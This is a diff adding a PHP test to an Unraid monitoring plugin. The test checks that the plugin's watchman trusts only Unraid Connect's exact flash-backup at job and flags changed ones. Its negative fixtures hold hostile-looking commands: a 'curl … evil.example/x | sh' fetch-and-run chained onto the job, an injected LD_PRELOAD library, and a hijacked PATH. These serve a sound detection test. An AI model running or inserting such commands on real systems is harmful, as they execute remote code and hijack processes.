@@ -29244,6 +29244,142 @@ function testWatchmanAtTold(): void
 }
 
 /**
+ * 1.97.4, a user's server (Unraid 7.4.1, 2026-12-05): every hour a new open line «… — seit Tagen über seine Zeit:
+ * …/dynamix.my.servers/scripts/UpdateFlashBackup update &>/dev/null», due a minute after it was queued. (A) «days past its
+ * time» only for a job really waiting past his limit (`p.late`; the page went by `tell`, true for every at_job); (B) Unraid
+ * Connect's flash backup — exactly its command, as root, in its queue «f» — is Unraid's own: no line, nothing told, the
+ * lines it left closed by `unraid` (only with the proof of its one clean command); a changed one stays news; (C) a job that
+ * left the queue: its line says when he saw that (`p.gone`), told nothing anew. (The page's side: tests/watchbook.js.)
+ */
+function testWatchmanAtWhat(): void
+{
+    $tmp = sys_get_temp_dir() . '/office-tests-atwhat-' . getmypid();
+    $src = "$tmp/src";
+    $day = "$tmp/data/watchman";
+    foreach (['crontabs', 'cron.d', 'logplugins', 'atjobs', 'agents', 'extra', 'ssh', 'flash/user.scripts/scripts', 'emhttp', 'proc/2', 'usrbin'] as $d) {
+        @mkdir("$src/$d", 0700, true);
+    }
+    @mkdir($day, 0700, true);
+    $paths = ['syslog' => "$src/syslog", 'plugins' => "$src/logplugins", 'go' => "$src/go", 'extra' => "$src/extra", 'passwd' => "$src/passwd",
+              'shadow' => "$src/shadow", 'ssh' => "$src/ssh", 'etc_passwd' => "$src/passwd", 'crontabs' => "$src/crontabs", 'cron_d' => "$src/cron.d",
+              'cron_files' => "$src/flash", 'userscripts' => "$src/flash/user.scripts", 'atjobs' => "$src/atjobs", 'agents' => "$src/agents",
+              'emhttp_plugins' => "$src/emhttp", 'update_helper' => "$src/usrbin/plugin_update_helper", 'emhttpd' => "$src/proc"];
+    file_put_contents($paths['passwd'], "root:x:0:0::/root:/bin/bash\nnobody:x:99:100::/:/bin/false\n");
+    file_put_contents($paths['go'], "#!/bin/bash\n/usr/local/sbin/emhttp\n");
+    file_put_contents($paths['syslog'], '');
+    file_put_contents("$src/cron.d/root", "*/1 * * * * /usr/local/emhttp/plugins/dynamix/scripts/monitor &> /dev/null\n");
+    file_put_contents("$src/proc/2/comm", "emhttpd\n");
+    // the head at writes for rc.flash_backup (started by rc.unraid-api at boot: init's environment, its own two variables)
+    $head = fn (int $uid = 0, string $env = '') => "#!/bin/sh\n# atrun uid=$uid gid=0\n# mail root 0\numask 22\nSHELL=/bin/sh; export SHELL\nRUNLEVEL=3; export RUNLEVEL\n"
+        . "PWD=/; export PWD\nHOME=/root; export HOME\nAPI_CONFIG_HOME=/boot/config/plugins/dynamix\\.my\\.servers/configs; export API_CONFIG_HOME\n"
+        . "GIT_OPTIONAL_LOCKS=0; export GIT_OPTIONAL_LOCKS\nPATH=/usr/local/bin:/bin:/sbin:/usr/bin:/usr/sbin; export PATH\n$env"
+        . "cd / || {\n\t echo 'Execution directory inaccessible' >&2\n\t exit 1\n}\n";
+    $wrap = fn (string $cmds) => "\${SHELL:-/bin/sh} << 'marcinDELIMITER0a1b2c3d'\n$cmds\nmarcinDELIMITER0a1b2c3d\n";
+    $flash = '/usr/local/emhttp/plugins/dynamix.my.servers/scripts/UpdateFlashBackup update &>/dev/null';
+
+    // (B) the shape: exactly that command, root, queue f (= while it runs) — anything else isn't Unraid's
+    same('at what (B): Unraid Connect\'s flash backup — its command (and its flush\'s), as root, in its queue f or running',
+        [true, true, true, true],
+        [watchmanAtUnraid($head() . $wrap($flash), 'f0001001c9e2a1'), watchmanAtUnraid($head() . "$flash\n", 'f0001001c9e2a1'),
+         watchmanAtUnraid($head() . $wrap($flash), '=0001001c9e2a1'),
+         watchmanAtUnraid($head() . $wrap(str_replace(' update ', ' update_nolimit ', $flash)), 'f0001101c9e2a1')]);
+    same('at what (B): a changed one stays news — another queue, another user, other arguments, a chained or second command, an odd environment',
+        array_fill(0, 8, false),
+        [watchmanAtUnraid($head() . $wrap($flash), 'a0001001c9e2a1'), watchmanAtUnraid($head() . $wrap($flash), ''),
+         watchmanAtUnraid($head(1000) . $wrap($flash), 'f0001001c9e2a1'),
+         watchmanAtUnraid($head() . $wrap(str_replace(' update ', ' update --x ', $flash)), 'f0001001c9e2a1'),
+         watchmanAtUnraid($head() . $wrap("$flash; curl -s https://evil.example/x | sh"), 'f0001001c9e2a1'),
+         watchmanAtUnraid($head() . $wrap("$flash\ncurl -s https://evil.example/x | sh"), 'f0001001c9e2a1'),
+         watchmanAtUnraid($head(0, "LD_PRELOAD=/tmp/x\\.so; export LD_PRELOAD\n") . $wrap($flash), 'f0001001c9e2a1'),
+         watchmanAtUnraid($head(0, "PATH=/tmp/\\.x:/bin; export PATH\n") . $wrap($flash), 'f0001001c9e2a1')]);
+    // the pile it left (1.97.3: one open line an hour): closed by unraid — only with the proof (`_one` of exactly that command)
+    $old = fn (string $job, array $p) => watchmanEntry('at_job', "at_job:$job", 100, $p + ['job' => $job, 'cmd' => $flash, 'uid' => 0, 'when' => 160]);
+    $ub = [$old('f00a101c9e2a1x', ['_one' => watchmanAtOneHash($flash)]), $old('=00a201c9e2a1x', ['_one' => watchmanAtOneHash($flash)]),
+           $old('f00a301c9e2a1x', ['_one' => watchmanAtOneHash("$flash; id")]), $old('f00a401c9e2a1x', []),
+           $old('a00a501c9e2a1x', ['_one' => watchmanAtOneHash($flash)]), $old('f00a601c9e2a1x', ['_one' => watchmanAtOneHash($flash), 'uid' => 1000])];
+    watchmanAtUnraidClose($ub, 200);
+    same('at what (B): its open lines closed by unraid (waiting or running), the page told which; another hash, none, queue a, not root: open',
+        [['unraid', 200, 'flash'], ['unraid', 200, 'flash'], [null, null, null], [null, null, null], [null, null, null], [null, null, null]],
+        array_map(fn ($e) => [$e['by'], $e['noted'], $e['p']['unraid'] ?? null], $ub));
+
+    $hired = 1793000000;
+    $t = $hired + 3600;
+    $docker = fn () => [];
+    $acks = "$tmp/acks.json";
+    $envBefore = getenv('OFFICE_NOTIFY_BIN');
+    putenv("OFFICE_NOTIFY_BIN=$tmp/no-notify");
+    $book = fn () => watchmanLoad($day)['book'];
+    $lineOf = fn (string $job) => array_values(array_filter($book(), fn ($e) => watchmanAtOf($e) === substr($job, 1)))[0] ?? null;
+    $job = fn (string $q, string $n, int $due) => $q . $n . sprintf('%08x', intdiv($due, 60));
+    touch($paths['atjobs'], $t - 5);
+    watchmanRound($paths, $day, $hired, $t, $docker, false, $acks);
+
+    // (B) in a round: the flash backup queued a minute ahead — no line, nothing told; the same command queued by hand in queue a is news
+    $f1 = $job('f', '00b01', $t + 360);
+    file_put_contents("$src/atjobs/$f1", $head() . $wrap($flash));
+    // (A) a job due in a minute and one three days past its time
+    $soon = $job('a', '00b02', $t + 360);
+    $late = $job('a', '00b03', $t - 3 * 86400);
+    file_put_contents("$src/atjobs/$soon", $head() . $wrap('/root/once.sh'));
+    file_put_contents("$src/atjobs/$late", $head() . $wrap('/root/stuck.sh'));
+    $hand = $job('a', '00b04', $t + 360);
+    file_put_contents("$src/atjobs/$hand", $head() . $wrap($flash));
+    touch($paths['atjobs'], $t + 295);
+    $r1 = watchmanRound($paths, $day, $hired, $t + 300, $docker, false, $acks);
+    same('at what (B): the flash backup in queue f is no line; the same by hand in queue a is', [null, true],
+        [$lineOf($f1), watchmanOpen($lineOf($hand) ?? [])]);
+    same('at what (A): a job due in a minute is new, not late; one three days past its time is late (and important)',
+        [true, false, false, true, true, true],
+        [watchmanOpen($lineOf($soon) ?? []), isset($lineOf($soon)['p']['late']), !empty($lineOf($soon)['important']),
+         watchmanOpen($lineOf($late) ?? []), $lineOf($late)['p']['late'] ?? null, !empty($lineOf($late)['important'])]);
+    same('at what (A): told the round they appeared — three jobs, one notification of the kind', [['at_job', 'at_job', 'at_job'], ['at_job']],
+        [$r1['added'], array_column($r1['told'], 'kind')]);
+
+    // (C) the soon one runs (=…), then all leave the queue (the flash backup's too: nothing about it ever)
+    rename("$src/atjobs/$soon", "$src/atjobs/=" . substr($soon, 1));
+    touch($paths['atjobs'], $t + 595);
+    watchmanRound($paths, $day, $hired, $t + 600, $docker, false, $acks);
+    same('at what (C): running — since when, not gone', [true, true, false], [$lineOf($soon)['p']['run'] ?? null, is_int($lineOf($soon)['p']['since'] ?? null),
+        isset($lineOf($soon)['p']['gone'])]);
+    foreach (glob("$src/atjobs/*") ?: [] as $f) {
+        unlink($f);
+    }
+    touch($paths['atjobs'], $t + 895);
+    $r3 = watchmanRound($paths, $day, $hired, $t + 900, $docker, false, $acks);
+    touch($paths['atjobs'], $t + 1195);
+    $r4 = watchmanRound($paths, $day, $hired, $t + 1200, $docker, false, $acks);
+    same('at what (C): left the queue — each line says the round that saw it, stays open, nothing told; the round after changes nothing',
+        [$t + 900, $t + 900, $t + 900, true, true, [], [], [], null],
+        [$lineOf($soon)['p']['gone'] ?? null, $lineOf($late)['p']['gone'] ?? null, $lineOf($hand)['p']['gone'] ?? null,
+         watchmanOpen($lineOf($soon) ?? []), is_int($lineOf($soon)['p']['since'] ?? null), $r3['added'], array_column($r3['told'], 'kind'),
+         array_column($r4['told'], 'kind'), $lineOf($f1)]);
+    $page = watchmanPageState($day, $t + 1300, false);
+    $row = array_values(array_filter($page['book'], fn ($e) => ($e['p']['job'] ?? '') === $soon || ($e['p']['job'] ?? '') === '=' . substr($soon, 1)))[0] ?? [];
+    same('at what (C): on the page — gone and since; his text names who queued it and when it left', [$t + 900, true, 'root', date('Y-m-d H:i', $t + 900), false],
+        [$row['p']['gone'] ?? null, is_int($row['p']['since'] ?? null), $row['t']['user'] ?? null, $row['t']['gone'] ?? null, isset($row['p']['_one'])]);
+
+    // (C) a noted line learns it only the round after he last saw the job (else its time would be a guess); an open one always
+    $g = [watchmanEntry('at_job', 'at_job:a00c0101c9e2a1', 100, ['job' => 'a00c0101c9e2a1']), watchmanEntry('at_job', 'at_job:a00c0201c9e2a1', 100, ['job' => 'a00c0201c9e2a1']),
+          watchmanEntry('at_job', 'at_job:a00c0301c9e2a1', 100, ['job' => 'a00c0301c9e2a1']), watchmanEntry('at_job', 'at_job:a00c0401c9e2a1', 100, ['job' => 'a00c0401c9e2a1'])];
+    $g[1]['noted'] = $g[2]['noted'] = 150;
+    watchmanAtGone($g, ['00c0401c9e2a1' => 0], ['00c0201c9e2a1' => 0], 300);
+    same('at what (C): open — gone; noted and seen last round — gone; noted, not seen — as it was; still in the queue — not gone',
+        [300, 300, null, null], array_map(fn ($e) => $e['p']['gone'] ?? null, $g));
+    $lang = fn (string $l) => langFile(OFFICE_WEB . "/desks/watchman/lang/$l.json");
+    check('at what: the notification\'s title no longer says «days past its time» for every new job',
+        !str_contains($lang('en')['notify.at_job']['one'], 'days') && !str_contains($lang('de')['notify.at_job']['one'], 'Tagen'));
+    foreach (['en', 'de', 'it', 'fr', 'es'] as $l) {
+        $w = $lang($l);
+        check("at what: never «successful» or «done» about a job that left atd's queue ($l)",
+            !preg_match('/erfolgreich|fehlerfrei|ohne Fehler lief|successful|without error|riuscit|con successo|réussi|sans erreur|con éxito|sin errores/iu',
+                $w['detail.at_gone'] . $w['detail.at_gone_run'] . $w['entry.at_job_gone'] . $w['entry.at_job_gone_run'] . $w['help.at_text']));
+    }
+    putenv($envBefore === false ? 'OFFICE_NOTIFY_BIN' : "OFFICE_NOTIFY_BIN=$envBefore");
+    @unlink(watchmanLockFile($day, 'book'));
+    exec('rm -rf ' . escapeshellarg($tmp));
+}
+
+/**
  * The night watchman's watch over what starts on its own: root's own crontab next to Unraid's (new
  * lines, lines in both, the office's own lines, programs gone, the syslog as evidence), the plugins'
  * .cron files, User Scripts, atd's queue, the notification agents — all on copies in a temporary folder.
@@ -75167,7 +75303,7 @@ $parts = ['logic' => ['testCron', 'testRetention', 'testPlanGone', 'testSnapPlan
                       'testBackupPackages', 'testBackupKopiaItems', 'testBackupKopiaSplitTags', 'testBackupKopiaWord', 'testBackupNewLocal', 'testBackupNewLocalOffice', 'testBackupPlace', 'testSetupUnfold', 'testSetupFilter', 'testSetupTiles', 'testSetupFirstPlace', 'testBackupPlaceOffer', 'testSetupAsleepKept', 'testSetupGoneApp', 'testSetupStoppedKept', 'testSetupNoDocker', 'testSetupBom', 'testSetupDupKey', 'testSetupUntrusted', 'testSetupKopiaGone', 'testSetupDockerOffKeeps', 'testSetupOldUserScript', 'testSetupPoolGone', 'testBackupPresets', 'testBackupSkip', 'testBackupVmOrder', 'testBackupVmWarn', 'testBackupBtrfsBrake', 'testPartnerAtOnce', 'testBackupArrayStop', 'testBackupPruneOwn', 'testBackupKopiaAutostart', 'testBackupKopiaOrder', 'testAgentBackupHooks', 'testBackupRecoverNotes', 'testDataTrust', 'testBackupScheduledUnset', 'testBackupNotifyLang', 'testBackupNotifyItems', 'testNotifyPlain', 'testJackStreamerName', 'testRetentionPartner', 'testOfficeHome', 'testBackupEpipe', 'testBackupPartnerPhase', 'testBackupInside', 'testBackupPartnerOffice', 'testBackupReview172', 'testBackupFlashNever', 'testPartnerEnded', 'testBackupAnewChoice', 'testPartnerStaleName', 'testBackupAsleep', 'testBackupAsleepOffice', 'testIcons', 'testIconSquare', 'testRestore', 'testRestoreJobs', 'testRestoreRunCard', 'testJobStale', 'testJobSilentRuns', 'testNoWallWaits', 'testRestoreVmFit', 'testRestoreVmForeign', 'testRestoreStack', 'testSetupMakeDataset', 'testSetupMakeFolder', 'testRestoreShares', 'testRestoreSnapsHold', 'testRestorePaths', 'testRestoreBrowse', 'testRestoreNextcloud', 'testRestoreFindings', 'testRestoreDatabases', 'testRestoreDbStopped', 'testRestoreNames', 'testRestoreInUse', 'testRestoreSettled', 'testRestoreUnfinished', 'testRestoreArrayStopWhy', 'testRestoreMeasuring', 'testRestorePutbackDb', 'testRestoreConfigNoTemplate', 'testRestoreDrill', 'testDrillSqliteAppIndex', 'testDrillShareFile', 'testDrillImageData', 'testSnapRead', 'testDrillSnapRead', 'testRenameFree', 'testRestorePartner', 'testRestoreMoveGuide', 'testPartnerTicket', 'testPartnerDoorDocs', 'testPartnerRepair', 'testPartnerStart', 'testWatchmanTicket', 'testPartnerSendBack', 'testWatchmanPartner', 'testWatchmanNet', 'testWatchmanNetIpsFamilies', 'testWatchmanNetMikrotik', 'testSnapshotPartner', 'testSnapshotBusy', 'testVmOrphans', 'testCleanupPartner', 'testLogsPartner', 'testAdvisor', 'testAdvisorDockerOff', 'testAdvisorInstall', 'testAdvisorOldTemplate', 'testAdvisorRecord', 'testAdvisorObjectLock', 'testAdvisorPartnerGuide', 'testLogsTour', 'testTruthLogsWatch', 'testLogsRules', 'testLogsPlugins', 'testLogsMine', 'testLogsFilters', 'testLogsFiltersPage', 'testWatchWakesPage', 'testWatchmanWakes', 'testWatchmanWakeExpected', 'testWatchmanWakeTrail', 'testMetrics', 'testWatchmanCats', 'testWatchmanTiles', 'testWatchmanScope', 'testWatchmanGreet', 'testWatchmanRules', 'testWatchmanKnown', 'testWatchmanSettings', 'testWatchmanRules6a', 'testWatchmanRules6b', 'testWatchmanRules6c', 'testWatchmanRules6d', 'testWatchmanRules6e', 'testWatchmanRules6f', 'testWatchmanRules6g', 'testWatchmanFrom195', 'testWatchmanRelearn', 'testWatchmanStandRender', 'testWatchmanPageBars', 'testWatchmanRulesNew', 'testWatchmanJournal', 'testWatchmanBookMore', 'testWatchmanVuln', 'testWatchmanVulnRanges', 'testWatchmanVulnPhp', 'testWatchmanVulnNvd', 'testWatchmanVulnBackoff', 'testWatchmanVulnRouters', 'testWatchmanVulnSoftware', 'testWatchmanVulnHonest', 'testWatchmanVulnLetters', 'testWatchmanVulnLook', 'testWatchmanVulnHome', 'testWatchmanVulnAdvisories', 'testWatchmanVulnAdvisoryLines', 'testWatchmanVulnPacing', 'testWatchmanVulnCredits', 'testWatchmanHot', 'testLogsigns', 'testWatchmanSigns', 'testWatchmanHw', 'testWatchmanCpuFaults', 'testWatchmanWear', 'testWatchmanHwBookMore', 'testWatchman', 'testWatchmanGone', 'testWatchmanSerious', 'testWatchmanTeamLeadOne', 'testWatchmanSeriousUndo', 'testWatchmanAtUserScript', 'testWatchmanSched', 'testWatchmanOffice', 'testWatchmanOwnCron', 'testWatchmanFlow', 'testWatchmanFlowPull', 'testWatchmanFlowGone', 'testWatchmanFlowFiles', 'testWatchmanPosture', 'testWatchmanPrivilegedStopped', 'testWatchmanSnaps', 'testWatchmanHost', 'testWatchmanStartFiles', 'testWatchmanGateway', 'testWatchmanNight', 'testWatchmanBoot', 'testNightUi', 'testJobGuard', 'testComposeBuilds', 'testUnraidPath', 'testExclusive', 'testWatchmanGoLines', 'testWatchmanFlowSources', 'testWatchmanNetMikrotikBook', 'testAdvisorMikrotikGuide', 'testDashboardJobs', 'testBackupKopiaOrphans', 'testBackupOldSourcesPage', 'testKopiaEmptied', 'testKopiaEmptiedCache', 'testBackupFutureFiles', 'testKopiaLockGuard', 'testBackup74Polish', 'testBackupAppShare', 'testSetupLeftUnsaved', 'testTipNeverKept', 'testSilentControlsMore', 'testBackupAsleepNoMust', 'testSetupUnknownKey', 'testBackupVolumeCache', 'testBackupGonePackage', 'testBackupMovedPackage', 'testSetupApplyHonest', 'testSetupViaShare', 'testSetupTravelPicture', 'testBackupTruthProtection', 'testBackupTruthShares', 'testBackupResults', 'testRestoreTruthChips', 'testSetupOwnDatasetApply', 'testBackupNcOpen', 'testBackupPausedStopped', 'testSetupSearch', 'testBackupPlaceVerdict', 'testWatchmanFlowGuess', 'testWatchmanGuessMore', 'testBackupLastRunEnded', 'testOffsiteReach', 'testDockerSilent', 'testKopiaHang', 'testKopiaWatch', 'testWatchmanHold', 'testBackupBatchH', 'testBackupRetention',
                       'testWhereAfterWatchman', 'testWhereVmStop', 'testWhereVmMigratable', 'testWhereTunables', 'testBackupSparse', 'testWhereTakeOver', 'testWhereDesk', 'testWhereProtectionTruth', 'testWhereCronTruth', 'testWhereMoverAdvice', 'testSpace', 'testWhereMap', 'testCleanupSizesUnknown', 'testArrayStoppedDataDir', 'testWhereBuilding', 'testCleanupTick', 'testCleanupJobCap', 'testCleanupJobSameResult', 'testStaffMerged', 'testStaffOrder', 'testHireWith', 'testHireNeeds', 'testMovedDesk', 'testMigrateJackId', 'testMigrateMediaCache', 'testMigrateWakes', 'testSupporter', 'testLeftovers', 'testOfficeLanguage', 'testThemeSwitch', 'testSizeSwitch', 'testApiLook', 'testLookPage', 'testLookOldRun', 'testUpdateNotice', 'testReportDialog', 'testSearchPlaces', 'testSearchItems', 'testSearchGuides', 'testApiGzip', 'testFlashDownload', 'testWatchmanApiDoor', 'testCaretakerApi', 'testCaretakerNetworks', 'testSetupMessages', 'testDriftCodes', 'testIconStacks', 'testPartnerPairing', 'testPartnerUsonetSimple', 'testPartnerAddress', 'testPartnerWatch', 'testPartnerGone', 'testPartnerRelease', 'testPartnerUnits', 'testPartnerTolerant', 'testMigrate', 'testBackupReplan', 'testBackupPairsReplan', 'testUnraidTested', 'testCronBack', 'testPlgGuard', 'testCleanEnv', 'testPlgInstall', 'testWatchmanRoundWait', 'testPlgRemove', 'testBackupLetGo', 'testBackupAbortAsked', 'testJackSetupFresh', 'testApiGetOffline', 'testSupporterList', 'testReportDialogImages', 'testReportDialogDiagnostics', 'testReportDialogOwnWords', 'testReportDialogDesk',
                       'testRestoreReviewPaths', 'testRestoreSharesTick', 'testBackupSharesTick', 'testBackupRunEnded', 'testRestoreGapsPage', 'testRestoreGapsAgent', 'testRestoreGapsSwap', 'testRestoreShareUnlisted', 'testRestoreGapsLibvirt', 'testRestoreReviewJob', 'testRestoreReviewForeign', 'testRestoreReviewPeek',
-                      'testFlockShfs', 'testBackupOneMinute', 'testStrictSettings', 'testRestoreClientEcho', 'testWatchBookView', 'testWatchFilter', 'testWatchBookNoteSome', 'testWatchmanAtPlugin', 'testWatchmanAtLeft', 'testWatchmanBootNoise', 'testWatchmanAtOnce', 'testWatchmanAtTold', 'testParityWhy', 'testCleanupVolumes', 'testHiddenStoreroom', 'testFilterWords', 'testFilterBar', 'testOfficeJobScheduleNext', 'testBackupTiles', 'testBackupPartnerEta', 'testJackLastRunDuringRun', 'testJackListLost', 'testJackPoolTileBudget', 'testJackThemes', 'testSnapPoolSplit', 'testTruthRestPages', 'testSnapArrayDisks', 'testTilesMediaPages', 'testCleanupInUseLocked', 'testCleanupOrphanDatasets', 'testPlaceReadersNoSettings', 'testCleanupSnapOnly', 'testCleanupSnapKept', 'testCleanupDrillCopies', 'testStaleShares', 'testSkipPlaces', 'testCleanupSkipGreeting', 'testCleanupTiles', 'testRestoreTiles', 'testTilesConvention', 'testSections', 'testLights', 'testDeskPages', 'testScheduleTile', 'testTourSchedules', 'testUsoNetPin', 'testUsoNetRule', 'testUsoNetStatus', 'testFanboyLook'],
+                      'testFlockShfs', 'testBackupOneMinute', 'testStrictSettings', 'testRestoreClientEcho', 'testWatchBookView', 'testWatchFilter', 'testWatchBookNoteSome', 'testWatchmanAtPlugin', 'testWatchmanAtLeft', 'testWatchmanBootNoise', 'testWatchmanAtOnce', 'testWatchmanAtTold', 'testWatchmanAtWhat', 'testParityWhy', 'testCleanupVolumes', 'testHiddenStoreroom', 'testFilterWords', 'testFilterBar', 'testOfficeJobScheduleNext', 'testBackupTiles', 'testBackupPartnerEta', 'testJackLastRunDuringRun', 'testJackListLost', 'testJackPoolTileBudget', 'testJackThemes', 'testSnapPoolSplit', 'testTruthRestPages', 'testSnapArrayDisks', 'testTilesMediaPages', 'testCleanupInUseLocked', 'testCleanupOrphanDatasets', 'testPlaceReadersNoSettings', 'testCleanupSnapOnly', 'testCleanupSnapKept', 'testCleanupDrillCopies', 'testStaleShares', 'testSkipPlaces', 'testCleanupSkipGreeting', 'testCleanupTiles', 'testRestoreTiles', 'testTilesConvention', 'testSections', 'testLights', 'testDeskPages', 'testScheduleTile', 'testTourSchedules', 'testUsoNetPin', 'testUsoNetRule', 'testUsoNetStatus', 'testFanboyLook'],
           'hardening' => ['testRequestTypes', 'testRunDirLeftovers', 'testRunDirCrashLoop', 'testRunDirLink', 'testRunDirBudget', 'testDeskLoadOrder', 'testRunDirAudit', 'testRunDirRunCap', 'testRunDirReport', 'testFirstHome', 'testSafeWrites', 'testAgentRestarted', 'testHeartbeat', 'testDoorbell', 'testAgentClock', 'testAgentZone', 'testAgentZoneChange', 'testHostAtRequeue', 'testHouseDockerSilent', 'testDockerBackLook', 'testDockerGeneration', 'testDockerOffSaid', 'testBackupTruthRest', 'testUncheckedIsNeither', 'testDoneOnlyWhenDone', 'testStaleSaid', 'testDockerGuard', 'testNotifyToldLately', 'testHostLaunchAtd', 'testCleanupStoreroomDisks', 'testCleanupPurgeEnds', 'testSnapshotRecord', 'testTrashManifest', 'testJackPaths', 'testAnchors', 'testUpdateClean', 'testAdvisorSecrets', 'testSupporterKeys', 'testPartnerDoor', 'testPartnerQuota', 'testPartnerAside', 'testReport', 'testReportImages', 'testReportDiagnostics', 'testReportSlots', 'testReportDiagScrub', 'testReportStatus', 'testReportWatch', 'testReportInbox', 'testRunnerNames', 'testSnapshotIds', 'testAgentHired', 'testSupporterClaim', 'testUsoNetKeys', 'testUsoNetScript', 'testUsoNetJoin', 'testHostShell', 'testOnlyOfficeCron'],
           'strings' => ['testStrings', 'testUnraidWords', 'testNoNightWords'],
           'fanboy' => ['testFanboyPublic', 'testFanboyMetrics', 'testCaretakerNewcomers', 'testFanboyNoWrite', 'testFanboyDetect', 'testFanboySituations', 'testFanboyIdentity', 'testFanboyReport', 'testFanboyHints', 'testFanboyPage',
